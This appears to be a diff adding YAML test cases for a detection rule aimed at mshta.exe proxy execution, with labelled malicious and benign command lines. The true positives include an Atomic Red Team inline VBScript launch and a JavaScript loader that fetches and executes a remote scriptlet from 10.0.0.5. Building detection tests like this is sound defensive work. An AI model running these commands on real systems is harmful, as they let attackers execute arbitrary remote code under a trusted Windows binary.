@@ -1,0 +1,14 @@
+true_positives:
+  - description: Atomic Red Team T1218.005 inline VBScript (OTRF dataset command line)
+    event:
+      Image: C:\Windows\System32\mshta.exe
+      CommandLine: mshta  vbscript:Execute("CreateObject(""Wscript.Shell"").Run ""powershell -noexit -command Get-Service sysmon"":close")
+  - description: Inline JavaScript loader
+    event:
+      Image: C:\Windows\SysWOW64\mshta.exe
+      CommandLine: mshta.exe javascript:a=GetObject("script:http://10.0.0.5/x.sct").Exec();close();
+true_negatives:
+  - description: Opening a local HTA file
+    event:
+      Image: C:\Windows\System32\mshta.exe
+      CommandLine: mshta.exe C:\Program Files\Vendor\setup.hta
